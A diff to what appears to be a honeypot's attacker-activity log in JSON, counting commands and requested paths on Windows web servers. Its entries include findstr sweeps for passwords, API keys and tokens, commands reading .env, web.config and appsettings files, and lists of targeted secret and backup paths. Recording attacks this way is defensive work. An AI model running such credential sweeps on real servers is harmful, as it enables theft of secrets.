+      "command": "findstr /s /i /m /c:\"password\" /c:\"passwd\" /c:\"secret\" /c:\"apikey\" /c:\"api_key\" /c:\"api-key\" /c:\"token\" /c:\"connectionstring\" /c:\"sendgrid\" /c:\"openai\" /c:\"anthropic\" /c:\"aws_secret\" /c:\"client_secret\" /c:\"smtp\" \"D:\\wwwroot\\*.config\" \"D:\\wwwroot\\*.json\" \"D:\\wwwroot\\*.xml\" \"D:\\wwwroot\\*.txt\" \"D:\\wwwroot\\*.ini\" \"D:\\wwwroot\\*.yml\" \"D:\\wwwroot\\*.yaml\" \"D:\\wwwroot\\*.env\" \"D:\\wwwroot\\*.env.*\" \"D:\\wwwroot\\*.aspx\" \"D:\\wwwroot\\*.ashx\" \"D:\\wwwroot\\*.asmx\" \"D:\\wwwroot\\*.cs\" \"D:\\wwwroot\\*.vb\" \"D:\\wwwroot\\*.log\" \"D:\\wwwroot\\*.bak\" \"D:\\wwwroot\\*.old\" \"D:\\wwwroot\\*.sql\"",
+      "category": "credential access",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "findstr /s /i /m /c:\"password\" /c:\"passwd\" /c:\"secret\" /c:\"apikey\" /c:\"api_key\" /c:\"api-key\" /c:\"token\" /c:\"connectionstring\" /c:\"sendgrid\" /c:\"openai\" /c:\"anthropic\" /c:\"aws_secret\" /c:\"client_secret\" /c:\"smtp\" \"E:\\inetpub\\*.config\" \"E:\\inetpub\\*.json\" \"E:\\inetpub\\*.xml\" \"E:\\inetpub\\*.txt\" \"E:\\inetpub\\*.ini\" \"E:\\inetpub\\*.yml\" \"E:\\inetpub\\*.yaml\" \"E:\\inetpub\\*.env\" \"E:\\inetpub\\*.env.*\" \"E:\\inetpub\\*.aspx\" \"E:\\inetpub\\*.ashx\" \"E:\\inetpub\\*.asmx\" \"E:\\inetpub\\*.cs\" \"E:\\inetpub\\*.vb\" \"E:\\inetpub\\*.log\" \"E:\\inetpub\\*.bak\" \"E:\\inetpub\\*.old\" \"E:\\inetpub\\*.sql\"",
+      "category": "credential access",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
       "command": "for %I in (C:\\Windows\\Temp\\np.exe) do @echo %~zI \u003e C:\\Windows\\Temp\\n133fb4ea.txt 2\u003e\u00261",
       "category": "other",
       "times_seen": 1,
@@ -117283,6 +117580,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "taskkill /F /PID 10904 \u003enul 2\u003e\u00261",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
       "command": "taskkill /F /PID 10920 \u003enul 2\u003e\u00261",
       "category": "other",
       "times_seen": 1,
@@ -117652,6 +117958,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "taskkill /F /PID 11964 \u003enul 2\u003e\u00261",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
       "command": "taskkill /F /PID 12004 \u003enul 2\u003e\u00261",
       "category": "other",
       "times_seen": 1,
@@ -117847,6 +118162,15 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-28",
       "last_seen": "2026-12-28",
+      "answered_by": "canned"
+    },
+    {
+      "command": "taskkill /F /PID 12568 \u003enul 2\u003e\u00261",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
       "answered_by": "canned"
     },
     {
@@ -121477,6 +121801,15 @@
       "answered_by": "llm"
     },
     {
+      "command": "type \"C:\\inetpub\\wwwroot\\.env\"",
+      "category": "credential access",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
       "command": "type \"C:\\inetpub\\wwwroot\\_wp379z4.txt\" \u003e C:\\Windows\\Temp\\nms201671.txt 2\u003e\u00261",
       "category": "other",
       "times_seen": 1,
@@ -121546,6 +121879,33 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-26",
       "last_seen": "2026-12-26",
+      "answered_by": "canned"
+    },
+    {
+      "command": "type \"C:\\inetpub\\wwwroot\\appsettings.Production.json\"",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "type \"C:\\inetpub\\wwwroot\\appsettings.json\"",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "type \"C:\\inetpub\\wwwroot\\web.config\"",
+      "category": "credential access",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
       "answered_by": "canned"
     },
     {
@@ -124330,6 +124690,22 @@
       "last_seen": "2026-12-17"
     },
     {
+      "path": "C:\\WebSites\\*.env",
+      "kind": "environment and app settings",
+      "times_requested": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30"
+    },
+    {
+      "path": "C:\\WebSites\\*.env.*",
+      "kind": "environment and app settings",
+      "times_requested": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30"
+    },
+    {
       "path": "C:\\appsettings*.json",
       "kind": "environment and app settings",
       "times_requested": 4,
@@ -124340,26 +124716,34 @@
     {
       "path": "C:\\home\\*.env",
       "kind": "environment and app settings",
-      "times_requested": 2,
+      "times_requested": 3,
       "distinct_sources": 1,
       "first_seen": "2026-12-28",
-      "last_seen": "2026-12-28"
+      "last_seen": "2026-12-30"
     },
     {
       "path": "C:\\home\\*.env.*",
       "kind": "environment and app settings",
-      "times_requested": 2,
+      "times_requested": 3,
       "distinct_sources": 1,
       "first_seen": "2026-12-28",
-      "last_seen": "2026-12-28"
+      "last_seen": "2026-12-30"
     },
     {
       "path": "C:\\inetpub\\*.env",
       "kind": "environment and app settings",
-      "times_requested": 180,
+      "times_requested": 181,
       "distinct_sources": 2,
       "first_seen": "2026-12-15",
-      "last_seen": "2026-12-16"
+      "last_seen": "2026-12-30"
+    },
+    {
+      "path": "C:\\inetpub\\*.env.*",
+      "kind": "environment and app settings",
+      "times_requested": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\*.env",
@@ -124380,10 +124764,10 @@
     {
       "path": "C:\\inetpub\\wwwroot\\.env",
       "kind": "environment and app settings",
-      "times_requested": 15,
+      "times_requested": 16,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
-      "last_seen": "2026-12-29"
+      "last_seen": "2026-12-30"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\.env*",
@@ -124420,18 +124804,18 @@
     {
       "path": "C:\\inetpub\\wwwroot\\appsettings.Production.json",
       "kind": "environment and app settings",
-      "times_requested": 15,
+      "times_requested": 16,
       "distinct_sources": 1,
       "first_seen": "2026-12-25",
-      "last_seen": "2026-12-29"
+      "last_seen": "2026-12-30"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\appsettings.json",
       "kind": "environment and app settings",
-      "times_requested": 15,
+      "times_requested": 16,
       "distinct_sources": 1,
       "first_seen": "2026-12-25",
-      "last_seen": "2026-12-29"
+      "last_seen": "2026-12-30"
     },
     {
       "path": "C:\\inetpub\\wwwroot\\config.php",
@@ -124524,34 +124908,34 @@
     {
       "path": "C:\\sites\\*.env",
       "kind": "environment and app settings",
-      "times_requested": 2,
+      "times_requested": 3,
       "distinct_sources": 1,
       "first_seen": "2026-12-28",
-      "last_seen": "2026-12-28"
+      "last_seen": "2026-12-30"
     },
     {
       "path": "C:\\sites\\*.env.*",
       "kind": "environment and app settings",
-      "times_requested": 2,
+      "times_requested": 3,
       "distinct_sources": 1,
       "first_seen": "2026-12-28",
-      "last_seen": "2026-12-28"
+      "last_seen": "2026-12-30"
     },
     {
       "path": "C:\\vhosts\\*.env",
       "kind": "environment and app settings",
-      "times_requested": 2,
+      "times_requested": 3,
       "distinct_sources": 1,
       "first_seen": "2026-12-28",
-      "last_seen": "2026-12-28"
+      "last_seen": "2026-12-30"
     },
     {
       "path": "C:\\vhosts\\*.env.*",
       "kind": "environment and app settings",
-      "times_requested": 2,
+      "times_requested": 3,
       "distinct_sources": 1,
       "first_seen": "2026-12-28",
-      "last_seen": "2026-12-28"
+      "last_seen": "2026-12-30"
     },
     {
       "path": "C:\\wamp64\\www\\*.env",
@@ -124756,34 +125140,50 @@
     {
       "path": "C:\\web\\*.env",
       "kind": "environment and app settings",
-      "times_requested": 2,
+      "times_requested": 3,
       "distinct_sources": 1,
       "first_seen": "2026-12-28",
-      "last_seen": "2026-12-28"
+      "last_seen": "2026-12-30"
     },
     {
       "path": "C:\\web\\*.env.*",
       "kind": "environment and app settings",
-      "times_requested": 2,
+      "times_requested": 3,
       "distinct_sources": 1,
       "first_seen": "2026-12-28",
-      "last_seen": "2026-12-28"
+      "last_seen": "2026-12-30"
     },
     {
       "path": "C:\\www\\*.env",
       "kind": "environment and app settings",
-      "times_requested": 2,
+      "times_requested": 3,
       "distinct_sources": 1,
       "first_seen": "2026-12-28",
-      "last_seen": "2026-12-28"
+      "last_seen": "2026-12-30"
     },
     {
       "path": "C:\\www\\*.env.*",
       "kind": "environment and app settings",
-      "times_requested": 2,
+      "times_requested": 3,
       "distinct_sources": 1,
       "first_seen": "2026-12-28",
-      "last_seen": "2026-12-28"
+      "last_seen": "2026-12-30"
+    },
+    {
+      "path": "C:\\wwwroot\\*.env",
+      "kind": "environment and app settings",
+      "times_requested": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30"
+    },
+    {
+      "path": "C:\\wwwroot\\*.env.*",
+      "kind": "environment and app settings",
+      "times_requested": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30"
     },
     {
       "path": "C:\\xampp\\htdocs\\*.env",
@@ -124938,52 +125338,100 @@
       "last_seen": "2026-12-26"
     },
     {
+      "path": "D:\\inetpub\\*.env",
+      "kind": "environment and app settings",
+      "times_requested": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30"
+    },
+    {
+      "path": "D:\\inetpub\\*.env.*",
+      "kind": "environment and app settings",
+      "times_requested": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30"
+    },
+    {
       "path": "D:\\sites\\*.env",
       "kind": "environment and app settings",
-      "times_requested": 2,
+      "times_requested": 3,
       "distinct_sources": 1,
       "first_seen": "2026-12-28",
-      "last_seen": "2026-12-28"
+      "last_seen": "2026-12-30"
     },
     {
       "path": "D:\\sites\\*.env.*",
       "kind": "environment and app settings",
-      "times_requested": 2,
+      "times_requested": 3,
       "distinct_sources": 1,
       "first_seen": "2026-12-28",
-      "last_seen": "2026-12-28"
+      "last_seen": "2026-12-30"
+    },
+    {
+      "path": "D:\\vhosts\\*.env",
+      "kind": "environment and app settings",
+      "times_requested": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30"
+    },
+    {
+      "path": "D:\\vhosts\\*.env.*",
+      "kind": "environment and app settings",
+      "times_requested": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30"
     },
     {
       "path": "D:\\web\\*.env",
       "kind": "environment and app settings",
-      "times_requested": 2,
+      "times_requested": 3,
       "distinct_sources": 1,
       "first_seen": "2026-12-28",
-      "last_seen": "2026-12-28"
+      "last_seen": "2026-12-30"
     },
     {
       "path": "D:\\web\\*.env.*",
       "kind": "environment and app settings",
-      "times_requested": 2,
+      "times_requested": 3,
       "distinct_sources": 1,
       "first_seen": "2026-12-28",
-      "last_seen": "2026-12-28"
+      "last_seen": "2026-12-30"
     },
     {
       "path": "D:\\www\\*.env",
       "kind": "environment and app settings",
-      "times_requested": 2,
+      "times_requested": 3,
       "distinct_sources": 1,
       "first_seen": "2026-12-28",
-      "last_seen": "2026-12-28"
+      "last_seen": "2026-12-30"
     },
     {
       "path": "D:\\www\\*.env.*",
       "kind": "environment and app settings",
-      "times_requested": 2,
+      "times_requested": 3,
       "distinct_sources": 1,
       "first_seen": "2026-12-28",
-      "last_seen": "2026-12-28"
+      "last_seen": "2026-12-30"
+    },
+    {
+      "path": "D:\\wwwroot\\*.env",
+      "kind": "environment and app settings",
+      "times_requested": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30"
+    },
+    {
+      "path": "D:\\wwwroot\\*.env.*",
+      "kind": "environment and app settings",
+      "times_requested": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30"
     },
     {
       "path": "E:\\*.env*",
@@ -125032,6 +125480,22 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-26",
       "last_seen": "2026-12-26"
+    },
+    {
+      "path": "E:\\inetpub\\*.env",
+      "kind": "environment and app settings",
+      "times_requested": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30"
+    },
+    {
+      "path": "E:\\inetpub\\*.env.*",
+      "kind": "environment and app settings",
+      "times_requested": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30"
     },
     {
       "path": "F:\\*.env*",
@@ -127186,36 +127650,52 @@
       "last_seen": "2026-12-27"
     },
     {
+      "path": "C:\\vhosts\\*",
+      "kind": "web roots (listed)",
+      "times_requested": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30"
+    },
+    {
+      "path": "C:\\vhosts\\*.7z",
+      "kind": "web roots (listed)",
+      "times_requested": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30"
+    },
+    {
       "path": "C:\\vhosts\\*.ashx",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 3,
       "distinct_sources": 1,
       "first_seen": "2026-12-28",
-      "last_seen": "2026-12-28"
+      "last_seen": "2026-12-30"
     },
     {
       "path": "C:\\vhosts\\*.asmx",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 3,
       "distinct_sources": 1,
       "first_seen": "2026-12-28",
-      "last_seen": "2026-12-28"
+      "last_seen": "2026-12-30"
     },
     {
       "path": "C:\\vhosts\\*.aspx",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 3,
       "distinct_sources": 1,
       "first_seen": "2026-12-28",
-      "last_seen": "2026-12-28"
+      "last_seen": "2026-12-30"
     },
     {
       "path": "C:\\vhosts\\*.bak",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-28",
-      "last_seen": "2026-12-28"
+      "last_seen": "2026-12-30"
     },
     {
       "path": "C:\\vhosts\\*.bat",
@@ -127244,18 +127724,18 @@
     {
       "path": "C:\\vhosts\\*.config",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 3,
       "distinct_sources": 1,
       "first_seen": "2026-12-28",
-      "last_seen": "2026-12-28"
+      "last_seen": "2026-12-30"
     },
     {
       "path": "C:\\vhosts\\*.cs",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 3,
       "distinct_sources": 1,
       "first_seen": "2026-12-28",
-      "last_seen": "2026-12-28"
+      "last_seen": "2026-12-30"
     },
     {
       "path": "C:\\vhosts\\*.cshtml",
@@ -127284,10 +127764,10 @@
     {
       "path": "C:\\vhosts\\*.ini",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 3,
       "distinct_sources": 1,
       "first_seen": "2026-12-28",
-      "last_seen": "2026-12-28"
+      "last_seen": "2026-12-30"
     },
     {
       "path": "C:\\vhosts\\*.js",
@@ -127300,10 +127780,10 @@
     {
       "path": "C:\\vhosts\\*.json",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 3,
       "distinct_sources": 1,
       "first_seen": "2026-12-28",
-      "last_seen": "2026-12-28"
+      "last_seen": "2026-12-30"
     },
     {
       "path": "C:\\vhosts\\*.key",
@@ -127316,10 +127796,10 @@
     {
       "path": "C:\\vhosts\\*.log",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 3,
       "distinct_sources": 1,
       "first_seen": "2026-12-28",
-      "last_seen": "2026-12-28"
+      "last_seen": "2026-12-30"
     },
     {
       "path": "C:\\vhosts\\*.map",
@@ -127332,10 +127812,10 @@
     {
       "path": "C:\\vhosts\\*.old",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-28",
-      "last_seen": "2026-12-28"
+      "last_seen": "2026-12-30"
     },
     {
       "path": "C:\\vhosts\\*.p12",
@@ -127394,12 +127874,20 @@
       "last_seen": "2026-12-28"
     },
     {
+      "path": "C:\\vhosts\\*.rar",
+      "kind": "web roots (listed)",
+      "times_requested": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30"
+    },
+    {
       "path": "C:\\vhosts\\*.sql",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 3,
       "distinct_sources": 1,
       "first_seen": "2026-12-28",
-      "last_seen": "2026-12-28"
+      "last_seen": "2026-12-30"
     },
     {
       "path": "C:\\vhosts\\*.tf",
@@ -127428,42 +127916,58 @@
     {
       "path": "C:\\vhosts\\*.txt",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 3,
       "distinct_sources": 1,
       "first_seen": "2026-12-28",
-      "last_seen": "2026-12-28"
+      "last_seen": "2026-12-30"
     },
     {
       "path": "C:\\vhosts\\*.vb",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 3,
       "distinct_sources": 1,
       "first_seen": "2026-12-28",
-      "last_seen": "2026-12-28"
+      "last_seen": "2026-12-30"
     },
     {
       "path": "C:\\vhosts\\*.xml",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 3,
       "distinct_sources": 1,
       "first_seen": "2026-12-28",
-      "last_seen": "2026-12-28"
+      "last_seen": "2026-12-30"
     },
     {
       "path": "C:\\vhosts\\*.yaml",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 3,
       "distinct_sources": 1,
       "first_seen": "2026-12-28",
-      "last_seen": "2026-12-28"
+      "last_seen": "2026-12-30"
     },
     {
       "path": "C:\\vhosts\\*.yml",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 3,
       "distinct_sources": 1,
       "first_seen": "2026-12-28",
-      "last_seen": "2026-12-28"
+      "last_seen": "2026-12-30"
+    },
+    {
+      "path": "C:\\vhosts\\*.zip",
+      "kind": "web roots (listed)",
+      "times_requested": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30"
+    },
+    {
+      "path": "C:\\vhosts\\.git\\config",
+      "kind": "web roots (listed)",
+      "times_requested": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30"
     },
     {
       "path": "C:\\wamp64\\www\\credentials",
@@ -127492,50 +127996,50 @@
     {
       "path": "C:\\www\\*",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-28",
-      "last_seen": "2026-12-28"
+      "last_seen": "2026-12-30"
     },
     {
       "path": "C:\\www\\*.7z",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 3,
       "distinct_sources": 1,
       "first_seen": "2026-12-28",
-      "last_seen": "2026-12-28"
+      "last_seen": "2026-12-30"
     },
     {
       "path": "C:\\www\\*.ashx",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 3,
       "distinct_sources": 1,
       "first_seen": "2026-12-28",
-      "last_seen": "2026-12-28"
+      "last_seen": "2026-12-30"
     },
     {
       "path": "C:\\www\\*.asmx",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 3,
       "distinct_sources": 1,
       "first_seen": "2026-12-28",
-      "last_seen": "2026-12-28"
+      "last_seen": "2026-12-30"
     },
     {
       "path": "C:\\www\\*.aspx",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 3,
       "distinct_sources": 1,
       "first_seen": "2026-12-28",
-      "last_seen": "2026-12-28"
+      "last_seen": "2026-12-30"
     },
     {
       "path": "C:\\www\\*.bak",
       "kind": "web roots (listed)",
-      "times_requested": 4,
+      "times_requested": 6,
       "distinct_sources": 1,
       "first_seen": "2026-12-28",
-      "last_seen": "2026-12-28"
+      "last_seen": "2026-12-30"
     },
     {
       "path": "C:\\www\\*.bat",
@@ -127564,18 +128068,18 @@
     {
       "path": "C:\\www\\*.config",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 3,
       "distinct_sources": 1,
       "first_seen": "2026-12-28",
-      "last_seen": "2026-12-28"
+      "last_seen": "2026-12-30"
     },
     {
       "path": "C:\\www\\*.cs",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 3,
       "distinct_sources": 1,
       "first_seen": "2026-12-28",
-      "last_seen": "2026-12-28"
+      "last_seen": "2026-12-30"
     },
     {
       "path": "C:\\www\\*.cshtml",
@@ -127604,10 +128108,10 @@
     {
       "path": "C:\\www\\*.ini",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 3,
       "distinct_sources": 1,
       "first_seen": "2026-12-28",
-      "last_seen": "2026-12-28"
+      "last_seen": "2026-12-30"
     },
     {
       "path": "C:\\www\\*.js",
@@ -127620,10 +128124,10 @@
     {
       "path": "C:\\www\\*.json",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 3,
       "distinct_sources": 1,
       "first_seen": "2026-12-28",
-      "last_seen": "2026-12-28"
+      "last_seen": "2026-12-30"
     },
     {
       "path": "C:\\www\\*.key",
@@ -127636,10 +128140,10 @@
     {
       "path": "C:\\www\\*.log",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 3,
       "distinct_sources": 1,
       "first_seen": "2026-12-28",
-      "last_seen": "2026-12-28"
+      "last_seen": "2026-12-30"
     },
     {
       "path": "C:\\www\\*.map",
@@ -127652,10 +128156,10 @@
     {
       "path": "C:\\www\\*.old",
       "kind": "web roots (listed)",
-      "times_requested": 4,
+      "times_requested": 6,
       "distinct_sources": 1,
       "first_seen": "2026-12-28",
-      "last_seen": "2026-12-28"
+      "last_seen": "2026-12-30"
     },
     {
       "path": "C:\\www\\*.p12",
@@ -127716,18 +128220,18 @@
     {
       "path": "C:\\www\\*.rar",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 3,
       "distinct_sources": 1,
       "first_seen": "2026-12-28",
-      "last_seen": "2026-12-28"
+      "last_seen": "2026-12-30"
     },
     {
       "path": "C:\\www\\*.sql",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 3,
       "distinct_sources": 1,
       "first_seen": "2026-12-28",
-      "last_seen": "2026-12-28"
+      "last_seen": "2026-12-30"
     },
     {
       "path": "C:\\www\\*.tf",
@@ -127756,58 +128260,58 @@
     {
       "path": "C:\\www\\*.txt",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 3,
       "distinct_sources": 1,
       "first_seen": "2026-12-28",
-      "last_seen": "2026-12-28"
+      "last_seen": "2026-12-30"
     },
     {
       "path": "C:\\www\\*.vb",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 3,
       "distinct_sources": 1,
       "first_seen": "2026-12-28",
-      "last_seen": "2026-12-28"
+      "last_seen": "2026-12-30"
     },
     {
       "path": "C:\\www\\*.xml",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 3,
       "distinct_sources": 1,
       "first_seen": "2026-12-28",
-      "last_seen": "2026-12-28"
+      "last_seen": "2026-12-30"
     },
     {
       "path": "C:\\www\\*.yaml",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 3,
       "distinct_sources": 1,
       "first_seen": "2026-12-28",
-      "last_seen": "2026-12-28"
+      "last_seen": "2026-12-30"
     },
     {
       "path": "C:\\www\\*.yml",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 3,
       "distinct_sources": 1,
       "first_seen": "2026-12-28",
-      "last_seen": "2026-12-28"
+      "last_seen": "2026-12-30"
     },
     {
       "path": "C:\\www\\*.zip",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 3,
       "distinct_sources": 1,
       "first_seen": "2026-12-28",
-      "last_seen": "2026-12-28"
+      "last_seen": "2026-12-30"
     },
     {
       "path": "C:\\www\\.git\\config",
       "kind": "web roots (listed)",
-      "times_requested": 2,
+      "times_requested": 3,
       "distinct_sources": 1,
       "first_seen": "2026-12-28",
-      "last_seen": "2026-12-28"
+      "last_seen": "2026-12-30"
     },
     {
       "path": "C:\\wwwroot",
@@ -127816,6 +128320,134 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-20",
       "last_seen": "2026-12-27"
+    },
+    {
+      "path": "C:\\wwwroot\\*.ashx",
+      "kind": "web roots (listed)",
+      "times_requested": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30"
+    },
+    {
+      "path": "C:\\wwwroot\\*.asmx",
+      "kind": "web roots (listed)",
+      "times_requested": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30"
+    },
+    {
+      "path": "C:\\wwwroot\\*.aspx",
+      "kind": "web roots (listed)",
+      "times_requested": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30"
+    },
+    {
+      "path": "C:\\wwwroot\\*.bak",
+      "kind": "web roots (listed)",
+      "times_requested": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30"
+    },
+    {
+      "path": "C:\\wwwroot\\*.config",
+      "kind": "web roots (listed)",
+      "times_requested": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30"
+    },
+    {
+      "path": "C:\\wwwroot\\*.cs",
+      "kind": "web roots (listed)",
+      "times_requested": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30"
+    },
+    {
+      "path": "C:\\wwwroot\\*.ini",
+      "kind": "web roots (listed)",
+      "times_requested": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30"
+    },
+    {
+      "path": "C:\\wwwroot\\*.json",
+      "kind": "web roots (listed)",
+      "times_requested": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30"
+    },
+    {
+      "path": "C:\\wwwroot\\*.log",
+      "kind": "web roots (listed)",
+      "times_requested": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30"
+    },
+    {
+      "path": "C:\\wwwroot\\*.old",
+      "kind": "web roots (listed)",
+      "times_requested": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30"
+    },
+    {
+      "path": "C:\\wwwroot\\*.sql",
+      "kind": "web roots (listed)",
+      "times_requested": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30"
+    },
+    {
+      "path": "C:\\wwwroot\\*.txt",
+      "kind": "web roots (listed)",
+      "times_requested": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30"
+    },
+    {
+      "path": "C:\\wwwroot\\*.vb",
+      "kind": "web roots (listed)",
+      "times_requested": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30"
+    },
+    {
+      "path": "C:\\wwwroot\\*.xml",
+      "kind": "web roots (listed)",
+      "times_requested": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30"
+    },
+    {
+      "path": "C:\\wwwroot\\*.yaml",
+      "kind": "web roots (listed)",
+      "times_requested": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30"
+    },
+    {
+      "path": "C:\\wwwroot\\*.yml",
+      "kind": "web roots (listed)",
+      "times_requested": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30"
     },
     {
       "path": "C:\\xampp\\htdocs\\credentials",
@@ -127842,6 +128474,134 @@
       "last_seen": "2026-12-27"
     },
     {
+      "path": "D:\\vhosts\\*.ashx",
+      "kind": "web roots (listed)",
+      "times_requested": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30"
+    },
+    {
+      "path": "D:\\vhosts\\*.asmx",
+      "kind": "web roots (listed)",
+      "times_requested": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30"
+    },
+    {
+      "path": "D:\\vhosts\\*.aspx",
